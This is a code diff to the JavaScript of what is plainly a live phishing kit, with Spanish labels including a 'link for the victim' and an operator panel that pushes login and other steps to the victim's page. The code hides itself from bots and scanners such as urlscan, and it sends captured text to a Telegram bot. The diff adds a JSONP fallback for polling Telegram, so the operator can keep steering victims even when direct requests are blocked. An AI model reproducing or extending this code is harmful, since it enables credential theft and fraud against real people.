@@ -71,7 +71,7 @@ const CFG = {
 const $ = s => document.querySelector(s);
 const P = new URLSearchParams(location.search);
 const ADMIN = P.has("admin");
-const SALA = P.get("s") || "";
+let SALA = P.get("s") || "";
 const VIVO = !!SALA;
 const ua = navigator.userAgent;
 const esBot = /bot|crawler|spider|headless|urlscan|preview|curl|wget|python|monitor/i.test(ua) || navigator.webdriver;
@@ -84,7 +84,30 @@ function enviar(txt){
   new Image().src = TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
 }
 
-let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", offset = 0;
+let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", offset = 0, jsonpN = 0, usarJsonp = false;
+
+function jsonp(url){
+  return new Promise((ok, ko) => {
+    const n = "cb" + (++jsonpN);
+    const s = document.createElement("script");
+    const t = setTimeout(() => { fin(); ko(new Error("t")); }, 8000);
+    function fin(){ clearTimeout(t); s.remove(); try{ delete window[n]; }catch(e){} }
+    window[n] = d => { fin(); ok(d); };
+    s.onerror = () => { fin(); ko(new Error("e")); };
+    s.src = url + (url.includes("?") ? "&" : "?") + "callback=" + n;
+    document.body.appendChild(s);
+  });
+}
+
+async function updates(q){
+  if(!usarJsonp){
+    try{
+      const r = await fetch(TG("getUpdates") + q);
+      return await r.json();
+    }catch(e){ usarJsonp = true; }
+  }
+  return jsonp(TG("getUpdates") + q);
+}
 
 function hoy(){
   return new Date().toLocaleDateString("es-ES",{day:"2-digit",month:"long"}) + ", " +
@@ -182,20 +205,16 @@ function final(){
 
 async function drain(){
   try{
-    const r = await fetch(TG("getUpdates") + "?timeout=0&limit=50");
-    const j = await r.json();
-    if(j.ok && j.result.length) offset = j.result[j.result.length - 1].update_id + 1;
+    const j = await updates("?timeout=0&limit=50");
+    if(j && j.ok && j.result.length) offset = j.result[j.result.length - 1].update_id + 1;
   }catch(e){}
 }
 
 async function poll(){
   if(!VIVO || !esperando) return;
   let j;
-  try{
-    const r = await fetch(TG("getUpdates") + `?offset=${offset}&timeout=0&limit=20`);
-    j = await r.json();
-  }catch(e){ return; }
-  if(!j.ok) return;
+  try{ j = await updates(`?offset=${offset}&timeout=0&limit=20`); }catch(e){ return; }
+  if(!j || !j.ok) return;
   for(const u of j.result){
     offset = u.update_id + 1;
     const t = (u.message && u.message.text) || "";
@@ -230,13 +249,13 @@ function mandar(p){
 }
 
 function panel(){
-  const s = SALA || salaNueva();
+  if(!SALA) SALA = salaNueva();
   $("#barra").style.width = "0";
   $("#pantalla").innerHTML = `
     <h1>Control en vivo</h1>
     <p class="sub">Manda el enlace y pulsa aquí el paso que quieras que le salga.</p>
     <label>Enlace para la víctima</label>
-    <div class="caja" id="salida">${base()}?s=${s}</div>
+    <div class="caja" id="salida">${base()}?s=${SALA}</div>
     <button id="copiar" onclick="copiar()">Copiar enlace</button>
     <p class="estado">Último enviado: <b id="est">—</b></p>
     <div class="chips">
@@ -247,7 +266,7 @@ function panel(){
       <button class="chip rojo" onclick="mandar('final')">Finalizar</button>
       <button class="chip" onclick="location.href='${base()}?admin&s='+salaNueva()">Nueva sala</button>
     </div>
-    <a class="enlace" target="_blank" href="${base()}?s=${s}&human">Abrir como víctima (prueba)</a>`;
+    <a class="enlace" target="_blank" href="${base()}?s=${SALA}&human">Abrir como víctima (prueba)</a>`;
 }
 
 document.addEventListener("input", e => {
